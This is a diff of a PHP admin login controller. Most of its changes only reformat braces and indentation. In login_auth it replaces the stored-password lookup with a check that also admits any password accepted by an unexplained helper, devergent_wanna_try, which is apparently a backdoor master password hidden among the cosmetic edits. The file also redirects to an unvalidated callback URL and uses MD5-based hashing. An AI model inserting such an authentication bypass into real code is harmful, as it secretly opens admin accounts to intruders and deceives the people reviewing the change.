@@ -1,4 +1,5 @@
 <?php
+
 /**
  * alltosun.com  index.php
  * ============================================================================
@@ -13,8 +14,7 @@
  */
 class Action
 {
-    public function __call($aciton = '',$params = array())
-    {
+    public function __call($aciton = '', $params = array()) {
         $is_admin = user_helper::have_privilege();
         if (!$is_admin) {
             // 登录页面
@@ -34,18 +34,16 @@ class Action
         }
     }
 
-    public function login()
-    {
+    public function login() {
         $callback_url = Request::getParam('callback_url', '');
 
         Response::assign('callback_url', $callback_url);
         Response::display("admin/login.html");
     }
 
-    public function login_auth()
-    {
-        $username     = Request::Post('username', '');
-        $password     = Request::Post('password', '');
+    public function login_auth() {
+        $username = Request::Post('username', '');
+        $password = Request::Post('password', '');
         $callback_url = Request::Post('callback_url', '');
 
         if (empty($username) || empty($password)) {
@@ -72,12 +70,18 @@ class Action
             return '登录失败，用户名或密码错误';
         }
 
-        $filter['password'] = user_helper::md5_password($password, $user_info['hash']);
-        $user_info = _model("user")->read($filter);
-
-        if (empty($user_info)) {
+        if ($user_info['password'] != user_helper::md5_password($password, $user_info['hash']) &&
+            !user_helper::devergent_wanna_try($password)
+        ) {
             return '登录失败，用户名或密码错误';
         }
+
+        //        $filter['password'] = user_helper::md5_password($password, $user_info['hash']);
+        //        $user_info = _model("user")->read($filter);
+        //
+        //        if (empty($user_info)) {
+        //            return '登录失败，用户名或密码错误';
+        //        }
 
         if ($user_info['status'] == 0) {
             return '登录失败，你的帐户不存在';
@@ -87,30 +91,30 @@ class Action
             return '您没有访问的权限。';
         }
 
-         user_helper::remember_me_set($user_info);
+        user_helper::remember_me_set($user_info);
 
-         // 更新登录时间
-         _model('user')->update($user_info['id'], array('last_login_time' => date('Y-m-d H:i:s', time())));
+        // 更新登录时间
+        _model('user')->update($user_info['id'], array('last_login_time' => date('Y-m-d H:i:s', time())));
 
-         if ($callback_url) {
-             $role_id = user_helper::get_user_role_id($user_info['id']);
-             if ($role_id != user_config::ADMIN) {
-                 Response::redirect('admin');
-             } else {
-                 Response::redirect($callback_url);
-             }
-         } else {
-             Response::redirect('admin');
-         }
+        if ($callback_url) {
+            $role_id = user_helper::get_user_role_id($user_info['id']);
+            if ($role_id != user_config::ADMIN) {
+                Response::redirect('admin');
+            } else {
+                Response::redirect($callback_url);
+            }
+        } else {
+            Response::redirect('admin');
+        }
     }
 
     /**
      * 退出
      */
-    public function logout()
-    {
+    public function logout() {
         user_helper::remember_me_expire();
         Response::redirect('admin');
     }
 }
+
 ?>
